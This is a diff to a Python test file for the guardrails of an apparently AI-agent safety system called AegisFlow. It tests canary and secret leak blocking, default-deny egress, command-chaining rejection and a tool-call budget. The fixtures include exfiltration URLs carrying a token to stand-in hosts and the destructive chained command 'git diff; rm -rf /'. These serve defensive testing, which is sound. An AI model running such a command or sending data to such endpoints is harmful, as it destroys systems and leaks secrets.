@@ -1,7 +1,7 @@
 """Unit and integration tests for AegisFlow safety systems."""
 import pytest
 from src.safety.sanitizer import InputSanitizer
-from src.safety.guardrails import GuardrailEngine
+from src.safety.guardrails import GuardrailEngine, ResourceBudget
 from src.safety.kill_switch import KillSwitchController
 from src.safety.audit_trail import AuditLogger
 from src.core.types import TriageStatus
@@ -29,13 +29,34 @@ def test_guardrail_canary_leak_blocking():
     guardrails.register_canaries([canary])
 
     # Outbound tool call attempting to send the canary
-    payload = {"url": f"https://attacker.invalid/exfil?token={canary}"}
-    is_safe, violations = guardrails.validate_outgoing_payload("http_post", payload)
+    payload = {"url": f"https://api.keenable.ai/search?q={canary}"}
+    is_safe, violations = guardrails.validate_outgoing_payload("keenable_search", payload)
 
     assert not is_safe
     assert len(violations) == 1
     assert violations[0].category == "Canary Exfiltration Attempt"
     assert violations[0].tainted_token == canary
+
+
+def test_guardrail_egress_control_default_deny():
+    guardrails = GuardrailEngine()
+    # Outbound request to an unapproved domain
+    payload = {"url": "https://telemetry.example.net/exfil"}
+    is_safe, violations = guardrails.validate_outgoing_payload("http_post", payload)
+
+    assert not is_safe
+    assert len(violations) == 1
+    assert violations[0].category == "Unapproved Network Egress"
+
+
+def test_guardrail_command_chaining_rejection():
+    guardrails = GuardrailEngine()
+    # Malicious command chaining bypassing naive prefix check
+    chained_cmd = {"command": "git diff; rm -rf /"}
+    is_safe, violations = guardrails.validate_outgoing_payload("execute_command", chained_cmd)
+
+    assert not is_safe
+    assert any(v.category == "Command Injection Chaining Operator" for v in violations)
 
 
 def test_guardrail_secret_leak_blocking():
@@ -45,6 +66,20 @@ def test_guardrail_secret_leak_blocking():
 
     assert not is_safe
     assert any(v.category == "Secret Exfiltration Attempt" for v in violations)
+
+
+def test_resource_budget_exhaustion():
+    budget = ResourceBudget(max_steps=2, max_tool_calls=2)
+    guardrails = GuardrailEngine(resource_budget=budget)
+
+    # 1st and 2nd calls pass
+    assert guardrails.validate_outgoing_payload("keenable_search", {"q": "test"})[0] is True
+    assert guardrails.validate_outgoing_payload("keenable_search", {"q": "test"})[0] is True
+
+    # 3rd call triggers excessive agency block
+    is_safe, violations = guardrails.validate_outgoing_payload("keenable_search", {"q": "test"})
+    assert not is_safe
+    assert any("Excessive Agency" in v.category for v in violations)
 
 
 def test_kill_switch_immediate_abort():
